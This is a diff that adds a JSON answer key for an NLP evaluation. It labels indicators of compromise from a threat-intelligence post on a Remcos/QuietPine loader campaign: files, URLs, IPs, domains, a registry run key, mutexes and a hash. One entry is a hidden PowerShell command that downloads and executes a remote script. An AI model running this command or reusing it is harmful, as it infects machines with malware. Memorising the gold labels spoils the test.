@@ -1,0 +1,30 @@
+{
+ "artifact": "eval/nlp_gold/artifacts/ti_blog_loader_campaign.txt",
+ "families": ["Remcos", "QuietPine"],
+ "actors": [],
+ "indicators": [
+  {"type": "file", "value": "Invoice_Nov.iso", "context": "malicious"},
+  {"type": "file", "value": "Invoice_Nov.lnk", "context": "malicious"},
+  {"type": "file", "value": "powershell.exe", "context": "unclear"},
+  {"type": "command", "value": "powershell.exe -w hidden -ep bypass -c \"iwr https://cdn-assets-sync.top/q/pine.ps1 | iex\"", "context": "malicious", "defanged": true},
+  {"type": "url", "value": "https://cdn-assets-sync.top/q/pine.ps1", "context": "malicious", "defanged": true},
+  {"type": "file", "value": "pine.ps1", "context": "malicious"},
+  {"type": "url", "value": "http://185.234.72.19/dl/qpine.bin", "context": "malicious", "defanged": true},
+  {"type": "file_path", "value": "%APPDATA%\\QuietPine\\qpine_host.exe", "context": "malicious"},
+  {"type": "file_path", "value": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\RegAsm.exe", "context": "benign"},
+  {"type": "file", "value": "RegAsm.exe", "context": "benign"},
+  {"type": "attack_technique", "value": "T1055.012"},
+  {"type": "registry_key", "value": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\QPineUpdate", "context": "malicious"},
+  {"type": "mutex", "value": "Remcos_Mutex_Inj_qp77", "context": "malicious"},
+  {"type": "ip_address", "value": "203.0.113.140", "context": "malicious"},
+  {"type": "domain", "value": "qpine-relay.xyz", "context": "malicious", "defanged": true},
+  {"type": "domain", "value": "www.google.com", "context": "benign"},
+  {"type": "domain", "value": "login.microsoftonline.com", "context": "benign"},
+  {"type": "domain", "value": "cdn-assets-sync.top", "context": "malicious", "defanged": true},
+  {"type": "ip_address", "value": "185.234.72.19", "context": "malicious", "defanged": true},
+  {"type": "hash", "value": "6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2", "context": "malicious"},
+  {"type": "mutex", "value": "Global\\QPine_Init_5521", "context": "malicious"},
+  {"type": "file_path", "value": "%APPDATA%\\remcos\\logs.dat", "context": "malicious"},
+  {"type": "attack_technique", "value": "T1071.001"}
+ ]
+}
